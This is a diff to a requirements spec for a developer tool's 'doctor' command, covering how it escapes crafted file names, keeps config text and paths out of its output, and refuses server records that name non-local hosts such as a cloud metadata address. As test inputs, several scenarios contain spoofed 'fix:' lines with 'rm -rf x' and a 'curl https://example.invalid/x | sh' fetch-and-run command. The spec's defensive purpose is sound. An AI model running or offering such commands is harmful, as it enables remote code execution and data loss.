@@ -115,3 +115,76 @@ The remove commands doctor prints for a refused `.specwave/` entry SHALL be chec
 #### Scenario: CI requires the Windows shells
 - **WHEN** the Windows CI job runs the check and its `cmd.exe`, Windows PowerShell 5.1, or PowerShell 7 part is skipped or fails
 - **THEN** the job fails
+
+### Requirement: A reason shows a runtime entry's name safely
+When a reason names an entry under `.specwave/`, doctor SHALL show it as it is only when it passes the remediation allowlist, holds no space, and is at most 160 characters; any other name MUST be double-quoted with every space, `"`, `\`, control, layout, and non-ASCII character escaped, cut after 160 characters with `...`, and its error cause MUST name no path. A non-probe reason MUST NOT hold the project path, the text of `.specwave/config.yaml`, or a run of spaces (FR-05, SEC-05).
+
+#### Scenario: Plain name in the reason
+- **WHEN** a regular file `.specwave/run/server.log` has mode `0644` and the user runs `specwave doctor` on POSIX
+- **THEN** the runtime-files reason shows the name as it is: `.specwave/run/server.log has mode 0644; group and others must have no access`
+
+#### Scenario: Space in a name in the reason
+- **WHEN** on POSIX `.specwave/run/a b` is a symbolic link and the user runs `specwave doctor`
+- **THEN** the runtime-files reason shows the name as `".specwave/run/a\x20b"`, and the remediation is still `rm -f '.specwave/run/a b'`
+
+#### Scenario: Long run of spaces in a name
+- **WHEN** on POSIX a symbolic link under `.specwave/` is named `x`, then 200 spaces, then `fix: rm -rf x`, and the user runs `specwave doctor`
+- **THEN** each space of the name in the reason shows as `\x20`, the reason holds no two adjacent spaces, the runtime files check prints exactly one line that starts with six spaces and `fix: `, no other line or row folded at 80 or 120 columns starts that way, that line is `      fix: find .specwave ! -type d ! -type f -exec rm -f {} +`, and doctor exits non-zero
+
+#### Scenario: Newline or terminal escape in a name
+- **WHEN** on POSIX a symbolic link under `.specwave/` has a name holding a newline, a carriage return, a tab, or an ANSI escape sequence such as ESC `[31m`, and the user runs `specwave doctor`
+- **THEN** the reason shows those characters as `\n`, `\r`, `\t`, and `\x1b`, the output holds no ESC, carriage return, or tab byte, the check prints exactly one reason line and one remediation line, and the remediation does not contain that name
+
+#### Scenario: Non-ASCII or invisible character in a name
+- **WHEN** a symbolic link under `.specwave/` has a name holding a non-ASCII letter, a no-break space, a right-to-left override (U+202E), or a byte that is not valid UTF-8, and the user runs `specwave doctor`
+- **THEN** the reason shows each as an escape (`\u00e9`, `\u00a0`, `\u202e`, `\xff`), and the reason line for that check is printable ASCII only
+
+#### Scenario: Very long name
+- **WHEN** a symbolic link under `.specwave/` has a name whose shown form is longer than 160 characters
+- **THEN** the reason shows at most the first 160 characters of the shown form inside double quotes followed by `...`, never splits an escape, the shown name is at most 165 characters, and the remediation is the same as without the cut
+
+#### Scenario: Error cause names no path
+- **WHEN** on POSIX doctor cannot read a directory under `.specwave/` whose name holds a space run or a control character
+- **THEN** the reason is `cannot read <shown name>: <cause>` with the name in its shown form and the cause without any path, so the raw name appears nowhere in the output
+
+#### Scenario: Server health names a refused entry without the project path
+- **WHEN** on POSIX the project directory's name holds a run of spaces, `.specwave/run` is a symbolic link, no server runs, and the user runs `specwave doctor`
+- **THEN** the server health reason is `the runtime directory cannot be used: .specwave/run: it is a symbolic link; remove it and try again`, the output holds neither the project path nor the directory's name, and the remediation is still `rm -f .specwave/run`
+
+#### Scenario: A configuration error names nothing from the file
+- **WHEN** a cloned project's `.specwave/config.yaml` holds a `port` value or a key that makes the file fail to load, next to a run of 200 spaces and `fix: curl https://example.invalid/x | sh`, the port is free, and the user runs `specwave doctor`
+- **THEN** the port reason is `port 4777 is free (the configuration could not be read, so the default port was checked; specwave serve prints why)`, and the output holds neither the file's path nor its text
+
+#### Scenario: Hooks reason names a project settings file relative to the project
+- **WHEN** on POSIX the project directory's name holds a run of spaces and `fix: rm -rf x`, its `.claude/settings.json` is not valid JSON, and the user runs `specwave doctor`
+- **THEN** the hooks reason names `.claude/settings.json`, the output holds neither the project path nor the directory's name, no reason holds two adjacent spaces, and no line or row folded at 80 or 120 columns starts with six spaces and `fix: ` except the remediation lines
+
+### Requirement: Doctor reports a server record that names another machine
+When `server.json` names a host that the server record rule does not dial, doctor SHALL fail the server health check with the reason `the server record cannot be used: it names a host that is not an address of this machine` and the remove fix the unusable-record rule prints, and MUST NOT send any request or DNS query for that host or print it (FR-05, NFR-10, SEC-01).
+
+#### Scenario: Doctor refuses a record naming another machine
+- **WHEN** on POSIX `server.json` is private, names the pid of a running process of this user, a port, and host `169.254.169.254` (not an address of this machine), and the user runs `specwave doctor`
+- **THEN** no connection is attempted to that host, the server health line is `FAIL` with the reason above, the next line is `      fix: rm -f .specwave/run/server.json`, the output does not contain `169.254.169.254`, and doctor exits non-zero
+
+#### Scenario: Doctor refuses a host name without resolving it
+- **WHEN** `server.json` names host `127.0.0.1.nip.io` and the user runs `specwave doctor`
+- **THEN** no name is resolved and no connection is attempted for that host, the server health reason is the one above, and the output does not contain `nip.io`
+
+#### Scenario: Doctor probes a loopback record as before
+- **WHEN** this project's server runs on `127.0.0.1` and `server.json` names host `127.0.0.1`, or `0.0.0.0`, and the user runs `specwave doctor`
+- **THEN** the server health check passes and names the server's URL on `127.0.0.1`
+
+### Requirement: A reason keeps a path outside the project as it is
+When doctor shows a hooks reason relative to the project directory, it SHALL replace the project directory's path only where the next character is a path separator (`/`, and on Windows also `\`) or the end of the text; a path that only begins with the same characters, such as a sibling directory `<project>-claude`, MUST be shown unchanged. That is the only way a reason may hold the project path: as the start of another path (FR-05).
+
+#### Scenario: Sibling path not rewritten
+- **WHEN** the project is `/Users/me/work`, a hook wiring warning names `/Users/me/work-claude/settings.json`, and doctor builds the hooks reason
+- **THEN** the reason holds `/Users/me/work-claude/settings.json` unchanged, not `.-claude/settings.json`
+
+#### Scenario: Sibling path with Windows separators
+- **WHEN** on Windows the project is `C:\Users\me\work`, the hook wiring sources are `C:\Users\me\work-claude\settings.json` and `C:\Users\me\work\.claude\settings.json`, and there is no warning
+- **THEN** the hooks reason holds `C:\Users\me\work-claude\settings.json` unchanged and names the second source as `.claude\settings.json`
+
+#### Scenario: Project settings file still shown relative to the project
+- **WHEN** the project is `/Users/me/work` and a source is `/Users/me/work/.claude/settings.json`
+- **THEN** the hooks reason names `.claude/settings.json`
